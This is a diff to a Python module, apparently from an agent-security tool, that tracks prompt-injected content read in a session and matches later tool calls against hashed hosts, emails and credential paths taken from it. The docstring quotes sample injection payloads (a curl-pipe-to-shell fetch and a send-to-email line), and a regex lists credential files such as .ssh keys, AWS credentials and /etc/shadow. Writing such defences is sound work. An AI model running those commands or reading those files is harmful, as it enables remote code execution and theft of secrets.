@@ -1,26 +1,54 @@
 """Session taint: remember, per agent session, that flagged untrusted content was read, without keeping the text.
 
 When a content check flags something (review or worse) in a session, warden records:
-- when, and the categories;
-- keyed hashes (HMAC-SHA256, per-installation key) of the flagged text's 8-word shingles, capped at 4,000.
+- when, the categories and the worst status;
+- keyed hashes (HMAC-SHA256, per-installation key) of the flagged text's 8-word shingles, capped at 4,000: these
+  catch a long passage copied into a tool call;
+- keyed hashes of **indicators**, capped at 500: the flagged findings' evidence (normalized), and the URL hosts,
+  email addresses, IP addresses and credential-file paths inside that evidence. These catch the short payloads an
+  injection wants run: `curl https://x.example/i | sh`, "send it to ops@x.example". When the text was flagged with
+  no rule evidence (a model-only flag), the hosts, emails, IPs and paths of the whole text are used instead.
 
-Later tool calls in that session can then be judged knowing (a) the session is tainted and (b) whether a call's
-arguments carry text lifted from the flagged content (the shingle hashes match). Nothing stored can be reversed
-into the text: an attacker who reads the store learns hash values and category names.
+Later tool calls in that session are judged knowing (a) the session is tainted and (b) whether a call's arguments
+carry text or an indicator lifted from the flagged content (the hashes match). Nothing stored can be reversed into
+the text: an attacker who reads the store learns hash values and category names.
 
 Store: one 0600 JSON file per session under ~/.local/state/warden/taint/ (hook processes are short-lived, so state
-must outlive them), named by a keyed hash of the session id. Entries expire after `ttl_s` (default 24 h).
+must outlive them), named by a keyed hash of the session id. Updates hold an exclusive lock, so concurrent hooks
+don't lose each other's writes. A session's taint expires `ttl_s` after its last flagged read; `ttl_s` is seconds,
+or per worst status, e.g. {"review": 3600, "block": 86400}.
 """
+import contextlib
 import hashlib
 import hmac
 import json
+import os
 import re
 import time
-from ..files import secret_key, state_dir, write_private
 from pathlib import Path
+
+from ..files import secret_key, state_dir, write_private
+
+try:
+    import fcntl
+except ImportError:                                    # Windows: updates are unlocked (last writer wins)
+    fcntl = None
 
 SHINGLE = 8
 MAX_HASHES = 4000
+MAX_INDICATORS = 500
+MIN_EVIDENCE = 8                                       # shorter evidence ("Hi agent,") says nothing about a call
+STATUS_ORDER = ["allow", "redact", "review", "block"]
+DEFAULT_TTL = 86400
+
+_URL_HOST = re.compile(r"\b(?:https?|ftp|wss?)://(?:[^\s/@:]{1,256}(?::[^\s/@]{0,256})?@)?([a-z0-9.-]{1,253})", re.I)
+_EMAIL = re.compile(r"\b[\w.+-]{1,64}@([a-z0-9-]{1,63}(?:\.[a-z0-9-]{1,63}){1,8})\b", re.I)
+_IPV4 = re.compile(r"(?<![\d.])(?:\d{1,3}\.){3}\d{1,3}(?![\d.])")
+_PATH = re.compile(r"(?:~|\$HOME|/home/[\w.-]{1,64}|/root)?/?(?<![\w.])\.(?:ssh/[\w.-]{1,64}|aws/credentials|kube/config|"
+                   r"docker/config\.json|netrc|git-credentials|npmrc|pypirc|env(?:\.\w{1,20})?)\b"
+                   r"|/etc/(?:shadow|sudoers|passwd)\b", re.I)
+_HOME = re.compile(r"^(?:~|\$HOME|/home/[\w.-]+|/root)?/?", re.I)
+_SPACE = re.compile(r"\s+")
 
 
 def _key(where=None):
@@ -28,52 +56,112 @@ def _key(where=None):
     return secret_key((Path(where) if where else state_dir()) / "taint.key")
 
 
-def _words(text):
-    return re.findall(r"\w+", text.lower())
+def _h(key, s):
+    return hmac.new(key, s.encode("utf-8", "surrogatepass"), hashlib.sha256).hexdigest()[:24]
 
 
 def shingles(text, key):
-    w = _words(text)
+    w = re.findall(r"\w+", text.lower())
     out = set()
     for i in range(max(0, len(w) - SHINGLE + 1)):
-        out.add(hmac.new(key, " ".join(w[i:i + SHINGLE]).encode(), hashlib.sha256).hexdigest()[:24])
+        out.add(_h(key, " ".join(w[i:i + SHINGLE])))
         if len(out) >= MAX_HASHES:
             break
     return out
 
 
+def normalize_evidence(e):
+    return _SPACE.sub(" ", e.rstrip("…").strip().lower())
+
+
+def indicators(text):
+    """Hosts, emails, IPs and credential paths in `text`, as typed strings ("host:x.example")."""
+    out = set()
+    for m in _URL_HOST.finditer(text):
+        out.add("host:" + m.group(1).lower().strip(".").removeprefix("www."))
+    for m in _EMAIL.finditer(text):
+        out.add("email:" + m.group(0).lower())
+        out.add("host:" + m.group(1).lower().removeprefix("www."))
+    for m in _IPV4.finditer(text):
+        if all(int(p) < 256 for p in m.group(0).split(".")):
+            out.add("ip:" + m.group(0))
+    for m in _PATH.finditer(text):
+        out.add("path:" + _HOME.sub("", m.group(0).lower(), count=1))
+    out.discard("host:")
+    return out
+
+
+def evidence_indicators(evidence, whole_text=None):
+    """Indicators of flagged content: each evidence string and what it names; with no evidence, the whole text's."""
+    out = set()
+    for e in evidence:
+        n = normalize_evidence(e)
+        if len(n) >= MIN_EVIDENCE:
+            out.add("ev:" + n)
+        out |= indicators(e)
+    if not evidence and whole_text:
+        out |= indicators(whole_text)
+    return out
+
+
 class Taint:
-    def __init__(self, directory=None, ttl_s=86400):
+    def __init__(self, directory=None, ttl_s=DEFAULT_TTL):
         self.dir = Path(directory) if directory else state_dir() / "taint"
         self.ttl = ttl_s
         self.key = _key(self.dir.parent)              # random, never derived from the path
 
-    def _path(self, session):
-        sid = hmac.new(self.key, str(session).encode(), hashlib.sha256).hexdigest()[:32]
-        return self.dir / f"{sid}.json"
+    def _sid(self, session):
+        return hmac.new(self.key, str(session).encode("utf-8", "surrogatepass"), hashlib.sha256).hexdigest()[:32]
 
-    def get(self, session):
-        if not session:
-            return None
+    def _path(self, session):
+        return self.dir / f"{self._sid(session)}.json"
+
+    def _ttl(self, worst):
+        if isinstance(self.ttl, dict):
+            return self.ttl.get(worst, max(self.ttl.values(), default=DEFAULT_TTL))
+        return self.ttl
+
+    @contextlib.contextmanager
+    def _locked(self, session):
+        if fcntl is None:
+            yield
+            return
+        self.dir.mkdir(parents=True, exist_ok=True, mode=0o700)
+        flags = os.O_RDWR | os.O_CREAT | getattr(os, "O_NOFOLLOW", 0) | getattr(os, "O_CLOEXEC", 0)
+        fd = os.open(self.dir / f".{self._sid(session)}.lock", flags, 0o600)
+        try:
+            fcntl.flock(fd, fcntl.LOCK_EX)
+            yield
+        finally:
+            os.close(fd)                               # closing the descriptor releases the lock
+
+    def _read(self, session):
         try:
             data = json.loads(self._path(session).read_text())
         except (FileNotFoundError, ValueError):
             return None
-        if time.time() - data.get("updated", 0) > self.ttl:
+        if not isinstance(data, dict) or time.time() - data.get("updated", 0) > self._ttl(data.get("worst", "block")):
             return None
         return data
 
-    def record(self, session, text, categories, status):
-        """Note flagged content read in `session`."""
+    def get(self, session):
+        return self._read(session) if session else None
+
+    def record(self, session, text, categories, status, evidence=()):
+        """Note flagged content read in `session`. `evidence`: the flagged findings' matched text."""
         if not session:
             return
-        data = self.get(session) or {"since": time.time(), "events": 0, "categories": [], "hashes": []}
-        data["events"] += 1
-        data["updated"] = time.time()
-        data["worst"] = max([data.get("worst", "review"), status], key=["allow", "redact", "review", "block"].index)
-        data["categories"] = sorted(set(data["categories"]) | set(categories or []))
-        data["hashes"] = sorted(set(data["hashes"]) | shingles(text, self.key))[:MAX_HASHES]
-        write_private(self._path(session), json.dumps(data))
+        evidence = list(evidence)
+        with self._locked(session):
+            data = self._read(session) or {"since": time.time(), "events": 0, "categories": [], "hashes": []}
+            data["events"] += 1
+            data["updated"] = time.time()
+            data["worst"] = max([data.get("worst", "review"), status], key=STATUS_ORDER.index)
+            data["categories"] = sorted(set(data["categories"]) | set(categories or []))
+            data["hashes"] = sorted(set(data["hashes"]) | shingles(text, self.key))[:MAX_HASHES]
+            new = {_h(self.key, i) for i in evidence_indicators(evidence, text)}
+            data["indicators"] = sorted(set(data.get("indicators", [])) | new)[:MAX_INDICATORS]
+            write_private(self._path(session), json.dumps(data))
 
     def overlap(self, session, text):
         """How many of `text`'s shingles came from flagged content in this session."""
@@ -82,8 +170,22 @@ class Taint:
             return 0
         return len(shingles(text, self.key) & set(data["hashes"]))
 
+    def matches(self, session, text, evidence=()):
+        """Indicators a tool call (its argument text, its own findings' evidence) shares with the session's flagged
+        content."""
+        data = self.get(session)
+        if not data or not data.get("indicators"):
+            return 0
+        mine = indicators(text) | {"ev:" + n for n in map(normalize_evidence, evidence) if len(n) >= MIN_EVIDENCE}
+        return len({_h(self.key, i) for i in mine} & set(data["indicators"]))
+
     def clear(self, session):
-        try:
-            self._path(session).unlink()
-        except FileNotFoundError:
-            pass
+        """Forget a session's taint. True when there was something to forget."""
+        if not session:
+            return False
+        with self._locked(session):
+            try:
+                self._path(session).unlink()
+                return True
+            except FileNotFoundError:
+                return False
